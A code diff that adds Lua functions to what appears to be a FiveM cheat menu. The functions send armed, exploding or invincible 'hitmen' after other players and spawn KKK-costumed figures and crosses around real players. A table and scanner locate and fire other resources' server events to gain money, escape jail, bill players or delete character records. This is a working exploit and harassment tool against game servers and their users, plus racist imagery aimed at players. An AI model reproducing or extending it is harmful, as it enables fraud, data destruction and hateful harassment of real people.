+        pcall(SetPedCombatMovement, ped, 3)
+        pcall(SetPedCombatAttributes, ped, 2, true)
+        pcall(SetPedCombatAttributes, ped, 3, false)
+        pcall(SetCombatFloat, ped, 0, 2.0)
+        pcall(SetCombatFloat, ped, 1, 6.0)
+        pcall(SetCombatFloat, ped, 3, 0.5)
+        pcall(SetCombatFloat, ped, 4, 2.0)
+        pcall(SetCombatFloat, ped, 5, 2.0)
+        pcall(SetCombatFloat, ped, 11, 2.0)
+        pcall(SetCombatFloat, ped, 13, 0.01)
+        pcall(SetCombatFloat, ped, 14, 0.01)
+        pcall(SetPedAccuracy, ped, accuracy or 75)
+        pcall(SetPedFiringPattern, ped, -957453492)
+        pcall(SetPedInfiniteAmmoClip, ped, true)
+    end
+
+    function LF.HitmanDress(ped, model)
+        if not LFIsPed(ped) then return end
+        if model == "mp_m_freemode_01" then
+            pcall(SetPedDefaultComponentVariation, ped)
+            if type(SetPedRandomComponentVariation) == "function" then
+                pcall(SetPedRandomComponentVariation, ped, true)
+            end
+        end
+    end
+
+    function LF.HitmanDriver(vehicle, modelHash, network)
+        local networked = network ~= false
+        if type(CreatePedInsideVehicle) == "function" then
+            local ok, ped = pcall(CreatePedInsideVehicle, vehicle, 4, modelHash, -1,
+                networked, false)
+            if ok and ped and ped ~= 0 then return ped end
+        end
+        local coords = GetEntityCoords(vehicle)
+        local ped = CreatePed(4, modelHash, coords.x, coords.y, coords.z, 0.0,
+            false, false)
+        if ped and ped ~= 0 then
+            pcall(SetPedIntoVehicle, ped, vehicle, -1)
+        end
+        return ped
+    end
+
+    function LF.HitmanFlee(ped, target)
+        if not LFIsPed(ped) then return end
+        local coords = GetEntityCoords(ped)
+        local awayX, awayY = 1.0, 0.0
+        if LFIsPed(target) then
+            local targetCoords = GetEntityCoords(target)
+            awayX = coords.x - targetCoords.x
+            awayY = coords.y - targetCoords.y
+            local length = math.sqrt(awayX * awayX + awayY * awayY)
+            if length > 0.1 then
+                awayX = awayX / length
+                awayY = awayY / length
+            else
+                awayX, awayY = 1.0, 0.0
+            end
+        end
+        pcall(TaskSmartFleeCoord, ped,
+            coords.x + awayX * 50.0, coords.y + awayY * 50.0, coords.z,
+            1000.0, 1000.0, false, false)
+    end
+
+    function LF.HitmanExplode(ped)
+        if not LFIsPed(ped) then return end
+        local coords = GetEntityCoords(ped)
+        pcall(SetEntityInvincible, ped, false)
+        pcall(AddExplosion, coords.x, coords.y, coords.z,
+            2, 1000.0, true, false, 0.0)
+    end
+
+    function LF.HitmanDrive(ped, vehicle, coords)
+        if not LFIsPed(ped) or not vehicle or vehicle == 0 then return end
+        pcall(TaskVehicleDriveToCoordLongrange, ped, vehicle,
+            coords.x, coords.y, coords.z, 200.0, 2883621, 5)
+    end
+
+    function LF.HitmanHeli(ped, vehicle, target, coords)
+        if not LFIsPed(ped) or not vehicle or vehicle == 0 then return end
+        local ok = pcall(TaskHeliMission, ped, vehicle, 0, target,
+            coords.x, coords.y, coords.z, 4, 20.0, 10.0, -1.0,
+            30, 10, 30.0, 0)
+        if not ok then LF.HitmanDrive(ped, vehicle, coords) end
+    end
+
+    function LF.RegisterHitman(ped, vehicle, target)
+        local record = {
+            ped = ped or 0,
+            veh = vehicle or 0,
+            target = target or 0,
+            extra = {},
+            expires = GetGameTimer() + 90000,
+        }
+        LF.hitmen[#LF.hitmen + 1] = record
+        if #LF.hitmen > 8 then
+            local oldest = table.remove(LF.hitmen, 1)
+            LF.RemoveHitman(oldest)
+        end
+        return record
+    end
+
+    function LF.RemoveHitman(record)
+        if not record then return end
+        for i = #LF.hitmen, 1, -1 do
+            if LF.hitmen[i] == record then table.remove(LF.hitmen, i) end
+        end
+        if record.extra then
+            for i = #record.extra, 1, -1 do
+                LF.DeleteEntity(record.extra[i])
+                record.extra[i] = nil
+            end
+        end
+        if record.ped and record.ped ~= 0 then LF.DeleteEntity(record.ped) end
+        if record.veh and record.veh ~= 0 then LF.DeleteEntity(record.veh) end
+        record.ped = 0
+        record.veh = 0
+    end
+
+    function LF.CleanupHitmen()
+        local now = GetGameTimer()
+        for i = #LF.hitmen, 1, -1 do
+            local record = LF.hitmen[i]
+            if not record or now >= (record.expires or 0)
+                or not DoesEntityExist(record.ped) then
+                LF.RemoveHitman(record)
+            end
+        end
+    end
+
+    function LF.ClearHitmen()
+        for i = #LF.hitmen, 1, -1 do
+            LF.RemoveHitman(LF.hitmen[i])
+        end
+        LF.hitmen = {}
+    end
+
+    function LF.SyncHitmanConfig()
+        local config = LF.hitmanConfig
+        if LF.items.hitMethod then
+            config.method = LF.items.hitMethod.selected or config.method
+        end
+        if LF.items.hitPed then
+            config.ped = LF.items.hitPed.selected or config.ped
+        end
+        if LF.items.hitWeapon then
+            config.weapon = LF.items.hitWeapon.selected or config.weapon
+        end
+        if LF.items.hitAccuracy then
+            config.accuracy = LF.items.hitAccuracy.value or config.accuracy
+        end
+        if LF.items.hitGod then
+            config.god = LF.items.hitGod.value
+        end
+        if LF.items.hitExplode then
+            config.explode = LF.items.hitExplode.value
+        end
+        return config
+    end
+
+    function LF.SendHit()
+        local target = LFSelectedPed()
+        if target == 0 then
+            LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+            return false
+        end
+        local now = GetGameTimer()
+        if now - (LF.lastHitAt or 0) < 1200 then
+            LFNotify("Hitman cooling down", LF_COLORS.blue)
+            return false
+        end
+        LF.lastHitAt = now
+
+        local config = LF.SyncHitmanConfig()
+        local pedEntry = LF_HIT_PEDS[config.ped] or LF_HIT_PEDS[1]
+        local weaponEntry = LF_WEAPONS[config.weapon] or LF_WEAPONS[1]
+        local method = tonumber(config.method) or 1
+        local accuracy = tonumber(config.accuracy) or 75
+        local targetCoords = GetEntityCoords(target)
+        local token = (LF.hitmanToken or 0) + 1
+        LF.hitmanToken = token
+
+        Citizen.CreateThread(function()
+            local pedHash = GetHashKey(pedEntry[2])
+            if not LFLoadModel(pedHash) then
+                SetModelAsNoLongerNeeded(pedHash)
+                LFNotify("Hitman ped model unavailable", LF_COLORS.red)
+                return
+            end
+            local weaponHash = GetHashKey(weaponEntry[2])
+            local function alive(record)
+                return token == LF.hitmanToken and record
+                    and LFIsPed(record.ped)
+                    and DoesEntityExist(record.ped)
+            end
+            local function finish(record, explode)
+                if not record then return end
+                if explode and LFIsPed(record.ped) then
+                    LF.HitmanExplode(record.ped)
+                elseif LFIsPed(record.ped) then
+                    LF.HitmanFlee(record.ped, target)
+                end
+                Wait(1500)
+                LF.RemoveHitman(record)
+            end
+            local function combatLoop(record, vehicle, heli)
+                while alive(record) and GetGameTimer() < record.expires do
+                    if not LFIsPed(target) or IsPedDeadOrDying(target, true) then
+                        finish(record, config.explode == true)
+                        return
+                    end
+                    if IsPedDeadOrDying(record.ped, true) then
+                        LF.RemoveHitman(record)
+                        return
+                    end
+                    LF.HitmanCombat(record.ped, accuracy)
+                    if heli then
+                        LF.HitmanHeli(record.ped, vehicle, target, GetEntityCoords(target))
+                    elseif vehicle then
+                        LF.HitmanDrive(record.ped, vehicle, GetEntityCoords(target))
+                    else
+                        pcall(TaskCombatPed, record.ped, target, 0, 16)
+                    end
+                    Wait(600)
+                end
+                LF.RemoveHitman(record)
+            end
+
+            if method == 1 or method == 2 then
+                local x = targetCoords.x + 5.0
+                local y = targetCoords.y + 5.0
+                local z = LF.GroundZ(x, y, targetCoords.z)
+                local ped = CreatePed(4, pedHash, x, y, z, 0.0, false, false)
+                SetModelAsNoLongerNeeded(pedHash)
+                if not LFIsPed(ped) then
+                    LFNotify("Hitman creation failed", LF_COLORS.red)
+                    return
+                end
+                SetEntityAsMissionEntity(ped, true, true)
+                LF.HitmanDress(ped, pedEntry[2])
+                pcall(GiveWeaponToPed, ped, weaponHash, 200, false, true)
+                if config.god then pcall(SetEntityInvincible, ped, true) end
+                LF.HitmanCombat(ped, accuracy)
+                pcall(TaskCombatPed, ped, target, 0, 16)
+                local record = LF.RegisterHitman(ped, 0, target)
+                if method == 2 then
+                    while alive(record) and GetGameTimer() < record.expires do
+                        if not LFIsPed(target) or IsPedDeadOrDying(target, true) then
+                            LF.RemoveHitman(record)
+                            return
+                        end
+                        local distance = LF.Distance(GetEntityCoords(ped), GetEntityCoords(target))
+                        if distance <= 1.7 then
+                            pcall(ClearPedTasks, ped)
+                            pcall(ClearPedTasksImmediately, ped)
+                            Wait(500)
+                            LF.HitmanExplode(ped)
+                            Wait(1200)
+                            LF.RemoveHitman(record)
+                            return
+                        end
+                        Wait(200)
+                    end
+                    LF.RemoveHitman(record)
+                else
+                    combatLoop(record, nil, false)
+                end
+                return
+            end
+
+            if method == 3 then
+                local vehicleName = tostring(config.vehicle or "sultan")
+                local vehicleHash = GetHashKey(vehicleName)
+                if vehicleHash == 0 or not LFLoadModel(vehicleHash) then
+                    SetModelAsNoLongerNeeded(vehicleHash)
+                    LFNotify("Hitman vehicle unavailable", LF_COLORS.red)
+                    SetModelAsNoLongerNeeded(pedHash)
+                    return
+                end
+                local x = targetCoords.x + 55.0
+                local y = targetCoords.y + 55.0
+                local z = LF.GroundZ(x, y, targetCoords.z)
+                local networked = LF.Networked()
+                local vehicle = CreateVehicle(vehicleHash, x, y, z, 0.0, networked, false)
+                SetModelAsNoLongerNeeded(vehicleHash)
+                if not vehicle or vehicle == 0 or not DoesEntityExist(vehicle) then
+                    SetModelAsNoLongerNeeded(pedHash)
+                    LFNotify("Hitman vehicle creation failed", LF_COLORS.red)
+                    return
+                end
+                SetEntityAsMissionEntity(vehicle, true, true)
+                if networked and type(Menu.EnsureNetworked) == "function" then
+                    pcall(Menu.EnsureNetworked, vehicle)
+                end
+                local driverOk, handle = pcall(LF.HitmanDriver, vehicle, pedHash, networked)
+                local ped = driverOk and handle or 0
+                SetModelAsNoLongerNeeded(pedHash)
+                if not LFIsPed(ped) then
+                    LF.DeleteEntity(vehicle)
+                    LFNotify("Hitman driver failed", LF_COLORS.red)
+                    return
+                end
+                SetEntityAsMissionEntity(ped, true, true)
+                LF.HitmanDress(ped, pedEntry[2])
+                pcall(GiveWeaponToPed, ped, weaponHash, 200, false, true)
+                if config.god then
+                    pcall(SetEntityInvincible, ped, true)
+                    pcall(SetEntityInvincible, vehicle, true)
+                end
+                pcall(SetDriverAbility, ped, 1.0)
+                pcall(SetDriverAggressiveness, ped, 1.0)
+                LF.HitmanCombat(ped, accuracy)
+                LF.HitmanDrive(ped, vehicle, targetCoords)
+                pcall(TaskCombatPed, ped, target, 0, 16)
+                local record = LF.RegisterHitman(ped, vehicle, target)
+                combatLoop(record, vehicle, false)
+                return
+            end
+
+            if method == 4 then
+                local heliName = tostring(config.heli or "buzzard")
+                local heliHash = GetHashKey(heliName)
+                if heliHash == 0 or not LFLoadModel(heliHash) then
+                    SetModelAsNoLongerNeeded(heliHash)
+                    SetModelAsNoLongerNeeded(pedHash)
+                    LFNotify("Hitman heli unavailable", LF_COLORS.red)
+                    return
+                end
+                local x = targetCoords.x + 150.0
+                local y = targetCoords.y + 150.0
+                local z = targetCoords.z + 80.0
+                local networked = LF.Networked()
+                local vehicle = CreateVehicle(heliHash, x, y, z, 0.0, networked, false)
+                SetModelAsNoLongerNeeded(heliHash)
+                if not vehicle or vehicle == 0 or not DoesEntityExist(vehicle) then
+                    SetModelAsNoLongerNeeded(pedHash)
+                    LFNotify("Hitman heli creation failed", LF_COLORS.red)
+                    return
+                end
+                SetEntityAsMissionEntity(vehicle, true, true)
+                if networked and type(Menu.EnsureNetworked) == "function" then
+                    pcall(Menu.EnsureNetworked, vehicle)
+                end
+                local pilotOk, handle = pcall(LF.HitmanDriver, vehicle, pedHash, networked)
+                local pilot = pilotOk and handle or 0
+                local record = LF.RegisterHitman(pilot, vehicle, target)
+                if not LFIsPed(pilot) then
+                    LF.RemoveHitman(record)
+                    SetModelAsNoLongerNeeded(pedHash)
+                    LFNotify("Hitman pilot failed", LF_COLORS.red)
+                    return
+                end
+                local crew = { pilot }
+                for seat = 0, 2 do
+                    local member
+                    if type(CreatePedInsideVehicle) == "function" then
+                        local ok, created = pcall(CreatePedInsideVehicle,
+                            vehicle, 4, pedHash, seat, networked, false)
+                        if ok then member = created end
+                    end
+                    if not member or member == 0 then
+                        local coords = GetEntityCoords(vehicle)
+                        member = CreatePed(4, pedHash, coords.x, coords.y, coords.z, 0.0, false, false)
+                        if member and member ~= 0 then
+                            pcall(SetPedIntoVehicle, member, vehicle, seat)
+                        end
+                    end
+                    if LFIsPed(member) then
+                        record.extra[#record.extra + 1] = member
+                        crew[#crew + 1] = member
+                    end
+                end
+                SetModelAsNoLongerNeeded(pedHash)
+                for i = 1, #crew do
+                    local member = crew[i]
+                    SetEntityAsMissionEntity(member, true, true)
+                    LF.HitmanDress(member, pedEntry[2])
+                    pcall(GiveWeaponToPed, member, weaponHash, 200, false, true)
+                    if config.god then pcall(SetEntityInvincible, member, true) end
+                    LF.HitmanCombat(member, accuracy)
+                    pcall(TaskCombatPed, member, target, 0, 16)
+                end
+                if config.god then pcall(SetEntityInvincible, vehicle, true) end
+                LF.HitmanHeli(pilot, vehicle, target, targetCoords)
+                combatLoop(record, vehicle, true)
+            end
+        end)
+        return true
+    end
+
+    function LF.KkkPed(x, y, z, heading)
+        local hash = GetHashKey("mp_m_freemode_01")
+        if not LFLoadModel(hash) then
+            SetModelAsNoLongerNeeded(hash)
+            return 0
+        end
+        local ped = CreatePed(4, hash, x, y, z, heading or 0.0, false, false)
+        SetModelAsNoLongerNeeded(hash)
+        if not LFIsPed(ped) then return 0 end
+        SetEntityAsMissionEntity(ped, true, true)
+        pcall(SetPedDefaultComponentVariation, ped)
+        pcall(SetPedComponentVariation, ped, 11, 107, 0, 2)
+        pcall(SetPedComponentVariation, ped, 3, 75, 0, 2)
+        pcall(SetPedComponentVariation, ped, 4, 23, 4, 2)
+        pcall(SetPedComponentVariation, ped, 6, 1, 1, 2)
+        pcall(SetPedComponentVariation, ped, 1, 52, 2, 2)
+        pcall(SetPedComponentVariation, ped, 8, 15, 0, 2)
+        pcall(SetPedHeadBlendData, ped, 0, 0, 0, 10, 10, 10, 1.0, 1.0, 1.0, true)
+        LF.TrackEntity(LF.kkkEntities, ped, 120000)
+        return ped
+    end
+
+    function LF.KkkScene()
+        Citizen.CreateThread(function()
+            local treeHash = GetHashKey("prop_tree_olive_cr2")
+            if LFLoadModel(treeHash) then
+                local tree = CreateObject(treeHash, 105.519, -1940.525, 18.503,
+                    false, false, false)
+                if tree and tree ~= 0 then
+                    SetEntityAsMissionEntity(tree, true, true)
+                    FreezeEntityPosition(tree, true)
+                    LF.TrackEntity(LF.kkkEntities, tree, 120000)
+                end
+                SetModelAsNoLongerNeeded(treeHash)
+            end
+            local peds = {
+                { 99.874, -1939.423, 19.803, 270.0 },
+                { 100.417, -1938.018, 19.803, 236.226 },
+                { 101.363, -1936.819, 19.803, 223.971 },
+                { 102.748, -1936.815, 19.803, 179.659 },
+                { 100.337, -1940.852, 19.803, 297.803 },
+                { 103.160, -1939.648, 21.803, 45.745 },
+            }
+            for i = 1, #peds do
+                local p = peds[i]
+                LF.KkkPed(p[1], p[2], p[3], p[4])
+                Wait(60)
+            end
+            local crossHash = GetHashKey("prop_fncwood_14a")
+            if LFLoadModel(crossHash) then
+                local cross = CreateObject(crossHash, 104.690, -1938.063, 20.003,
+                    true, true, true)
+                if cross and cross ~= 0 then
+                    SetEntityAsMissionEntity(cross, true, true)
+                    FreezeEntityPosition(cross, true)
+                    LF.TrackEntity(LF.kkkEntities, cross, 120000)
+                end
+                SetModelAsNoLongerNeeded(crossHash)
+            end
+            LFNotify("KKK scene spawned", LF_COLORS.green)
+        end)
+    end
+
+    function LF.MassKkk()
+        local targets = LFAllPlayers()
+        if #targets == 0 then
+            LFNotify("No players in range", LF_COLORS.blue)
+            return
+        end
+        local count = math.min(#targets, 6)
+        Citizen.CreateThread(function()
+            for i = 1, count do
+                local ped = targets[i].ped
+                if LFIsPed(ped) then
+                    local c = GetEntityCoords(ped)
+                    LF.KkkPed(c.x + 1.5, c.y, c.z, 0.0)
+                    LF.KkkPed(c.x - 1.5, c.y, c.z, 0.0)
+                    local crossHash = GetHashKey("prop_fncwood_14a")
+                    if LFLoadModel(crossHash) then
+                        local cross = CreateObject(crossHash, c.x, c.y + 1.5, c.z,
+                            true, true, true)
+                        if cross and cross ~= 0 then
+                            SetEntityAsMissionEntity(cross, true, true)
+                            FreezeEntityPosition(cross, true)
+                            LF.TrackEntity(LF.kkkEntities, cross, 120000)
+                        end
+                        SetModelAsNoLongerNeeded(crossHash)
+                    end
+                end
+                Wait(120)
+            end
+        end)
+        LFNotify(("KKK sent to %d player(s)"):format(count), LF_COLORS.green)
+    end
+
+    LF.TRIGGER_DEFS = {
+        { name = "vangelico_get", resource = "esx_vangelico_robbery", match = "vangelico", file = "client/esx_vangelico_robbery_cl.lua", lookfor = "ClearPedTasksImmediately.GetPlayerPed.-1..", noparam = true },
+        { name = "vangelico_sell", resource = "esx_vangelico_robbery", match = "vangelico", file = "client/esx_vangelico_robbery_cl.lua", lookfor = "FreezeEntityPosition.playerPed, false.", noparam = true },
+        { name = "coke_field", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'CokeField' then", noparam = true },
+        { name = "coke_process", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'CokeProcessing' then", noparam = true },
+        { name = "coke_sell", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'CokeDealer' then", noparam = true },
+        { name = "meth_field", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'MethField' then", noparam = true },
+        { name = "meth_process", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'MethProcessing' then", noparam = true },
+        { name = "meth_sell", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'MethDealer' then", noparam = true },
+        { name = "weed_field", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'WeedField' then", noparam = true },
+        { name = "weed_process", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'WeedProcessing' then", noparam = true },
+        { name = "weed_sell", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'WeedDealer' then", noparam = true },
+        { name = "opium_field", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'OpiumField' then", noparam = true },
+        { name = "opium_process", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'OpiumProcessing' then", noparam = true },
+        { name = "opium_sell", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "elseif CurrentAction == 'OpiumDealer' then", noparam = true },
+        { name = "stop_field_coke", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "CurrentAction = nil", noparam = true },
+        { name = "stop_process_coke", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "estCoke", noparam = true },
+        { name = "stop_sell_coke", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "sformCoke", noparam = true },
+        { name = "stop_field_meth", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "stopSell", noparam = true },
+        { name = "stop_process_meth", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "tMeth", noparam = true },
+        { name = "stop_sell_meth", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "sformMeth", noparam = true },
+        { name = "stop_field_weed", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "stopSellM", noparam = true },
+        { name = "stop_process_weed", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "vestWeed", noparam = true },
+        { name = "stop_sell_weed", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "ransformWeed", noparam = true },
+        { name = "stop_field_opium", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "stopSellW", noparam = true },
+        { name = "stop_process_opium", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "stopHarvest", noparam = true },
+        { name = "stop_sell_opium", resource = "esx_illegal_drugs", match = "drugs", file = "client/esx_illegal_drugs_cl.lua", lookfor = "formOpium", noparam = true },
+        { name = "dmv_pay", resource = "esx_dmvschool", match = "dmvschool", file = "client/main.lua", lookfor = ", Config.Prices%b[]", noparam = false },
+        { name = "dmv_getlicense", resource = "esx_dmvschool", match = "dmvschool", file = "client/main.lua", lookfor = ", %b''", noparam = false },
+        { name = "esx", resource = "esx_ambulancejob", match = "ambulancejob", file = "client/main.lua", lookfor = ", function%b() ESX = obj end", noparam = false },
+        { name = "gcphone_posttweet", resource = "gcphone", match = "phone", file = "client/twitter.lua", lookfor = ", data.username or '', data.password or '', data.message", noparam = false },
+        { name = "gcphone_createtwiteracc", resource = "gcphone", match = "phone", file = "client/twitter.lua", lookfor = ", data.username, data.password, data.avatarUrl", noparam = false },
+        { name = "gcphone_logintwitteracc", resource = "gcphone", match = "phone", file = "client/twitter.lua", lookfor = ", data.username, data.password", noparam = false },
+        { name = "vehicleshop_ownedveh", resource = "esx_vehicleshop", match = "vehiclejob", file = "client/main.lua", lookfor = ", vehicleProps", noparam = false },
+        { name = "police_exploit", resource = "esx_policejob", match = "policej", file = "client/main.lua", lookfor = ", GetPlayerServerId%b(),", noparam = false },
+        { name = "carry_exploit", resource = "CarryPeople", match = "carry", file = "cl_carry.lua", lookfor = ", closestPlayer,", noparam = false },
+        { name = "carrypeople_stop", resource = "CarryPeople", match = "carry", file = "cl_carry.lua", lookfor = ",target", noparam = false },
+        { name = "qalle_jailer", resource = "esx-qalle-jail", match = "qalle", file = "client/client.lua", lookfor = ", function%(newJailTime%)", noparam = false },
+        { name = "community", resource = "esx_policejob", match = "policej", file = "client/main.lua", lookfor = ", player, c", noparam = false },
+        { name = "truckerjob_pay", resource = "esx_truckerjob", match = "truckerjob", file = "client/main.lua", lookfor = ", amount", noparam = false },
+        { name = "gopostal_pay", resource = "gopostal_job", match = "gopostal", file = "client/cl.lua", lookfor = ", currentJobPay", noparam = false },
+        { name = "qalle_unjail", resource = "esx-qalle-jail", match = "jail", file = "client/client.lua", lookfor = ", jailTime%)", noparam = false },
+        { name = "esx_status_refillstatus", resource = "esx_status", match = "status", file = "client/main.lua", lookfor = ", function%(name, val%)", noparam = false },
+        { name = "send_bill", resource = "esx_policejob", match = "policejob", file = "client/main.lua", lookfor = ", GetPlayerServerId%b(), 'society_police', _U%b(), data.current.amount", noparam = false },
+        { name = "communityservice_finishservice", resource = "ESX_CommunityService", match = "CommunityService", file = "client/main.lua", lookfor = ", function%(source%)", noparam = false },
+        { name = "garbagejob_pay", resource = "esx_garbagejob", match = "garbagejob", file = "client/main.lua", lookfor = ", amount%)", noparam = false },
+        { name = "Hostage_Exploit", resource = "TakeHostage", match = "hostage", file = "cl_takehostage.lua", lookfor = ", closestPlayer,", noparam = false },
+        { name = "Money_Wash", resource = "esx_moneywash", match = "wash", file = "client/main.lua", lookfor = ", amount, zone", noparam = false },
+        { name = "Money_Wash_Zone", resource = "esx_moneywash", match = "wash", file = "config.lua", lookfor = "%] = %{", noparam = false },
+        { name = "Money_Wash_Old", resource = "esx_moneywash", match = "wash", file = "client/main.lua", lookfor = ", amount", noparam = false },
+        { name = "delete_DB", resource = "esx_kashacters", match = "kashacters", file = "client/main.lua", lookfor = ", data.charid%)", noparam = false },
+    }
+
+    function LF.TriggerResource(def)
+        if not def then return nil end
+        if type(GetResourceState) == "function"
+            and GetResourceState(def.resource) == "started" then
+            return def.resource
+        end
+        if type(GetNumResources) ~= "function"
+            or type(GetResourceByFindIndex) ~= "function" then
+            return nil
+        end
+        local count = GetNumResources() or 0
+        for i = 0, count - 1 do
+            local resource = GetResourceByFindIndex(i)
+            if type(resource) == "string"
+                and resource:lower():find(def.match or def.resource, 1, true)
+                and GetResourceState(resource) == "started" then
+                return resource
+            end
+        end
+        return nil
+    end
+
+    function LF.TriggerScripts(def, resource)
+        local scripts = {}
+        if type(LoadResourceFile) == "function" then
+            local ok, data = pcall(LoadResourceFile, resource, def.file)
+            if ok and type(data) == "string" and #data > 0 then
+                scripts[#scripts + 1] = data
+                return scripts
+            end
+        end
+        if type(Susano) ~= "table" or type(Susano.GetResourceFiles) ~= "function" then
+            return scripts
+        end
+        local ok, files = pcall(Susano.GetResourceFiles, resource)
+        if not ok or type(files) ~= "table" then return scripts end
+        local limit = math.min(#files, 120)
+        for i = 1, limit do
+            local file = files[i]
+            if type(file) == "string" and type(LoadResourceFile) == "function" then
+                local readOk, data = pcall(LoadResourceFile, resource, file)
+                if readOk and type(data) == "string" and #data > 0 then
+                    scripts[#scripts + 1] = data
+                end
+            end
+        end
+        return scripts
+    end
+
+    function LF.ExtractTrigger(script, lookfor)
+        if type(script) ~= "string" or type(lookfor) ~= "string" then return nil end
+        local from = 1
+        while true do
+            local first, last = string.find(script, lookfor, from, true)
+            if not first then
+                first, last = string.find(script, lookfor, from, false)
+            end
+            if not first then return nil end
+            local chunkStart = math.max(1, first - 700)
+            local chunk = script:sub(chunkStart, math.min(#script, last + 700))
+            local bestEvent, bestDistance = nil, 1.0e9
+            local searchFrom = 1
+            while true do
+                local eventStart, eventEnd, event =
+                    string.find(chunk, 'TriggerServerEvent%s*%(%s*["\']([^"\']+)["\']',
+                        searchFrom)
+                if not eventStart then break end
+                local distance = math.abs((chunkStart + eventStart - 1) - first)
+                if distance < bestDistance then
+                    bestDistance = distance
+                    bestEvent = event
+                end
+                searchFrom = eventEnd + 1
+            end
+            if bestEvent then return bestEvent end
+            from = last + 1
+        end
+    end
+
+    function LF.DiscoverTrigger(def)
+        local resource = LF.TriggerResource(def)
+        if not resource then return nil end
+        local scripts = LF.TriggerScripts(def, resource)
+        local stop = type(def.name) == "string" and def.name:sub(1, 5) == "stop_"
+        for i = 1, #scripts do
+            local event = LF.ExtractTrigger(scripts[i], def.lookfor)
+            if event then
+                if not stop then return event end
+                local lower = event:lower()
+                local hasStop = lower:find("stop", 1, true)
+                    or lower:find("harvest", 1, true)
+                    or lower:find("transform", 1, true)
+                    or lower:find("sell", 1, true)
+                local hasStart = lower:find("start", 1, true)
+                if hasStop and not hasStart then return event end
+            end
+        end
+        return nil
+    end
+
+    function LF.ScanServerTriggers()
+        if LF.serverScanning then
+            LFNotify("Server scan already running", LF_COLORS.blue)
+            return false
+        end
+        if type(LoadResourceFile) ~= "function"
+            and (type(Susano) ~= "table" or type(Susano.GetResourceFiles) ~= "function") then
+            LFNotify("Resource file access unavailable", LF_COLORS.red)
+            return false
+        end
+        LF.serverScanning = true
+        Citizen.CreateThread(function()
+            local found = 0
+            for i = 1, #LF.TRIGGER_DEFS do
+                local def = LF.TRIGGER_DEFS[i]
+                local ok, event = pcall(LF.DiscoverTrigger, def)
+                if ok and event then
+                    LF.serverEvents[def.name] = event
+                    found = found + 1
+                end
+                if i % 2 == 0 then Wait(0) end
+            end
+            LF.serverScanning = false
+            LF.serverScanned = true
+            LFNotify(("%d server trigger(s) discovered"):format(found), LF_COLORS.green)
+        end)
+        return true
+    end
+
+    function LF.ServerEvent(name)
+        return LF.serverEvents[name]
+    end
+
+    function LF.RequireServer(name)
+        local event = LF.serverEvents[name]
+        if not event then
+            local now = GetGameTimer()
+            if now - (LF.serverMissingAt or 0) > 3000 then
+                LF.serverMissingAt = now
+                LFNotify("Trigger unavailable: " .. tostring(name), LF_COLORS.red)
+            end
+            return nil
+        end
+        return event
+    end
+
+    function LF.SendServer(name, ...)
+        local event = LF.RequireServer(name)
+        if not event then return false end
+        local ok = pcall(TriggerServerEvent, event, ...)
+        if not ok then
+            local now = GetGameTimer()
+            if now - (LF.serverLastFailAt or 0) > 3000 then
+                LF.serverLastFailAt = now
+                LFNotify("Server trigger failed: " .. tostring(name), LF_COLORS.red)
+            end
+        end
+        return ok
+    end
+
+    function LF.SendLocal(name, ...)
+        local event = LF.RequireServer(name)
+        if not event then return false end
+        local ok = pcall(TriggerEvent, event, ...)
+        if not ok then
+            LFNotify("Local trigger failed: " .. tostring(name), LF_COLORS.red)
+        end
+        return ok
+    end
+
+    function LF.TriggerStatus()
+        local count = 0
+        for _ in pairs(LF.serverEvents) do count = count + 1 end
+        LFNotify(("%d/%d trigger(s) discovered"):format(count, #LF.TRIGGER_DEFS),
+            count > 0 and LF_COLORS.green or LF_COLORS.grey)
+    end
+
+    -- -----------------------------------------------------------------------
+    -- RESOURCE DUMPER
+    --
+    -- The resource list comes from the game's own resource registry. The file
+    -- list comes from Susano.GetResourceFiles when the build exposes it, with
+    -- a manifest parse as the fallback. A dump is read-only: LoadResourceFile,
+    -- console output and the executor clipboard. No event is sent and no file
+    -- is written to the server.
+    -- -----------------------------------------------------------------------
+    LF.dumpResources = LF.dumpResources or {}
+    LF.dumpFiles = LF.dumpFiles or {}
+    LF.dumpResource = LF.dumpResource or ""
+
+    function LF.ResourceNames()
